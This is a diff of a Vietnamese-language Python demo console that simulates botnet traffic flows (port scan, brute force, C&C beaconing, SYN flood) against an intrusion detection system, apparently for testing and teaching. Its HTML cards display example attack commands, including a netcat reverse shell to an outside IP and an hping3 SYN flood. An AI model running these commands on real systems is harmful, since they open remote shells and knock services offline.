@@ -168,7 +168,7 @@ def launch_scenario(scenario_name, attacker_ip="192.168.1.105 (Attacker-Kali)", 
             time.sleep(0.08)
 
     elif scenario_name == "torii_cnc":
-        # Kịch bản 3: Mã độc Torii kết nối C&C ẩn mình (beaconing phiên dài, lưu lượng nhỏ cổng 4444/6667/8443)
+        # Kịch bản 3: C&C mô phỏng (beaconing phiên dài qua cổng 4444/6667/8443 do nhóm chọn cho luật L2)
         for p in [4444, 6667, 4444, 8443]:
             o_bytes = random.randint(48, 160)
             r_bytes = random.randint(32, 96)
@@ -521,7 +521,7 @@ class AttackerWebHandler(BaseHTTPRequestHandler):
                 </div>
                 <div>
                     <h1>Red Team · Botnet Flow Simulator</h1>
-                    <p>Phát luồng mô phỏng 3 họ Mirai / Hajime / Torii tới Trạm gác AI NIDS (:5000)</p>
+                    <p>Phát luồng mô phỏng kiểm thử (Quét cổng, Brute-Force, C&amp;C, SYN Flood, Okiru) tới Trạm gác AI NIDS (:5000)</p>
                 </div>
             </div>
             <span class="badge">DEMO CONSOLE :9090</span>
@@ -541,7 +541,7 @@ class AttackerWebHandler(BaseHTTPRequestHandler):
         <section class="grid">
             <div class="card">
                 <div>
-                    <div class="card-head"><h3>Mirai / Hajime Port Scan</h3><span class="tag">8 flows</span></div>
+                    <div class="card-head"><h3>Mirai Port Scan</h3><span class="tag">8 flows</span></div>
                     <p>Gửi cờ TCP SYN (S0, resp_bytes=0) dò các cổng Telnet/ADB/HTTP.</p>
                     <code class="cmd">nmap -sS -p 22,23,2323,80,5555,8080</code>
                 </div>
@@ -557,15 +557,15 @@ class AttackerWebHandler(BaseHTTPRequestHandler):
             </div>
             <div class="card">
                 <div>
-                    <div class="card-head"><h3>Torii C&amp;C Beaconing</h3><span class="tag">4 flows</span></div>
-                    <p>Kết nối ngược phiên dài qua cổng 4444, 6667, 8443 về máy chủ điều khiển.</p>
+                    <div class="card-head"><h3>C&amp;C mô phỏng</h3><span class="tag">4 flows</span></div>
+                    <p>Kết nối ngược phiên dài qua cổng 4444, 6667, 8443 (cổng đáng ngờ do nhóm chọn cho luật L2).</p>
                     <code class="cmd">nc 185.220.101.45 4444 -e /bin/sh</code>
                 </div>
-                <button class="btn btn-atk" onclick="runAttack('torii_cnc', this)">Run C&amp;C Beaconing</button>
+                <button class="btn btn-atk" onclick="runAttack('torii_cnc', this)">Run C&amp;C mô phỏng</button>
             </div>
             <div class="card">
                 <div>
-                    <div class="card-head"><h3>Hajime DDoS SYN Flood</h3><span class="tag">10 flows</span></div>
+                    <div class="card-head"><h3>SYN Flood mô phỏng</h3><span class="tag">10 flows</span></div>
                     <p>Bắn dồn dập gói tin SYN làm tràn bảng kết nối cổng HTTP 80.</p>
                     <code class="cmd">hping3 -S --flood -p 80 target</code>
                 </div>
@@ -724,8 +724,8 @@ if __name__ == "__main__":
             ("benign_traffic", "KỊCH BẢN 0: LƯU LƯỢNG THIẾT BỊ IoT SẠCH (BENIGN)", "192.168.1.20 (SmartHome-User)"),
             ("mirai_port_scan", "KỊCH BẢN 1: MIRAI HORIZONTAL PORT SCAN (QUÉT CỔNG)", "192.168.1.105 (Attacker-Mirai)"),
             ("mirai_bruteforce", "KỊCH BẢN 2: MIRAI TELNET BRUTE-FORCE (DÒ MẬT KHẨU)", "192.168.1.106 (Attacker-Brute)"),
-            ("torii_cnc", "KỊCH BẢN 3: TORII BOTNET C&C COMMUNICATION", "192.168.1.107 (Infected-Torii)"),
-            ("hajime_ddos", "KỊCH BẢN 4: HAJIME BOTNET DDoS SYN FLOOD", "192.168.1.108 (Attacker-DDoS)"),
+            ("torii_cnc", "KỊCH BẢN 3: C&C MÔ PHỎNG (CỔNG LUẬT L2)", "192.168.1.107 (Sim-CnC)"),
+            ("hajime_ddos", "KỊCH BẢN 4: SYN FLOOD MÔ PHỎNG", "192.168.1.108 (Sim-SYNFlood)"),
         ]
         if args.include_okiru:
             demo_scenarios.append(
